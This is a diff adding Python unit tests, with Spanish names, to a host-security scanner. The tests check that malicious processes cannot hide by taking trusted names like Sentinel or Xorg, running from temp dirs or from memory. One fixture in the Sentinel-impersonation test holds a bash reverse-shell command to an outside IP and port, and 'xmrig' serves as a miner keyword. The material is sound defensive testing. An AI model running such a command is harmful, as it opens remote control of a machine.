@@ -156,6 +156,50 @@ class SinProcTests(unittest.TestCase):
             self.assertEqual(hostcheck.hidden_pids(), [])
 
 
+class DisfracesTests(unittest.TestCase):
+    """Ponerse un nombre conocido no puede bastar para que un proceso pase inadvertido."""
+
+    def escanear(self, comm, exe, dice_ser_sentinel=True):
+        with mock.patch.object(hostcheck.plataforma, "tiene_proc", return_value=True), mock.patch.object(hostcheck, "_procesos_proc", return_value=[("4242", comm, exe, lambda: dice_ser_sentinel)]):
+            return [(p["sev"], p["kind"]) for p in hostcheck.proc_scan(["/tmp", "/dev/shm"], ["xmrig"], set())]
+
+    def test_llamarse_sentinel_no_esconde_un_programa_peligroso(self):
+        self.assertEqual(self.escanear("sentinel", "/tmp/sentinel"), [("high", "ejecuta_desde_temporal")])
+        self.assertEqual(self.escanear("xmrig", "/opt/x/sentinel"), [("critical", "minero")])
+        self.assertEqual(self.escanear("sentinel", "/home/ana/sentinel (deleted)"), [("high", "binario_borrado")])
+        self.assertEqual(self.escanear("python3", "/usr/bin/python3.10 (deleted)"), [])                 # actualizaron Python bajo Sentinel
+        self.assertEqual(self.escanear("python3", "/usr/bin/python3.10 (deleted)", False), [("low", "reinicio_pendiente")])
+
+    def test_un_programa_solo_en_memoria_se_avisa(self):
+        self.assertEqual(self.escanear("kworker", "/memfd:x (deleted)"), [("high", "ejecuta_desde_memoria")])
+        with mock.patch.object(hostcheck, "_es_del_administrador", return_value=True):
+            self.assertEqual(self.escanear("runc", "/memfd:runc_cloned:/proc/self/exe (deleted)", False), [])
+        with mock.patch.object(hostcheck, "_es_del_administrador", return_value=False):
+            self.assertEqual(len(self.escanear("runc", "/memfd:runc_cloned:/proc/self/exe (deleted)", False)), 1)
+
+    def test_llamarse_xorg_no_basta_para_leer_el_teclado(self):
+        def teclado(comm, exe, uid=0, modo=0o755):
+            with mock.patch.object(hostcheck.os, "readlink", return_value=exe), mock.patch.object(hostcheck.os, "stat", return_value=mock.Mock(st_uid=uid, st_mode=0o100000 | modo)):
+                return hostcheck._es_programa_del_sistema("/proc/4242", comm)
+        self.assertTrue(teclado("Xorg", "/usr/lib/xorg/Xorg")); self.assertTrue(teclado("gnome-session-b", "/usr/libexec/gnome-session-binary"))
+        self.assertTrue(teclado("gsd-media-keys", "/usr/libexec/gsd-media-keys (deleted)"))
+        self.assertFalse(teclado("Xorg", "/usr/bin/python3.10"))                      # se renombró
+        self.assertFalse(teclado("Xorg", "/home/ana/Xorg", uid=1000))
+        self.assertFalse(teclado("Xorg", "/opt/Xorg", modo=0o777))
+
+    def test_nombrar_sentinel_no_basta_para_ser_sentinel(self):
+        def es(argv, exe="/usr/bin/python3.10"):
+            with mock.patch("builtins.open", mock.mock_open(read_data=b"\x00".join(argv) + b"\x00")), mock.patch.object(hostcheck.os, "readlink", return_value=exe):
+                return hostcheck.es_sentinel_en_marcha("4242")
+        bueno = [b"python3", b"-I", b"-c", hostcheck.LANZADOR, os.fsencode(hostcheck.RAIZ), b"ui"]
+        self.assertTrue(es(bueno))
+        self.assertFalse(es(bueno, "/bin/bash"))
+        self.assertFalse(es([b"bash", b"-c", b"bash -i >& /dev/tcp/203.0.113.9/4444 # sentinel"], "/bin/bash"))
+        self.assertFalse(es([b"python3", b"-I", b"-c", b"import socket", os.fsencode(hostcheck.RAIZ)]))
+        with open(os.path.join(hostcheck.RAIZ, "bin", "sentinel"), "rb") as f:
+            self.assertIn(hostcheck.LANZADOR, f.read())                               # si cambia el lanzador, hay que cambiarlo aquí
+
+
 class CuentasMacTests(unittest.TestCase):
     def test_cuentas_con_pwd(self):
         P = lambda n, uid, sh: pwd.struct_passwd((n, "*", uid, uid, "", "/", sh))
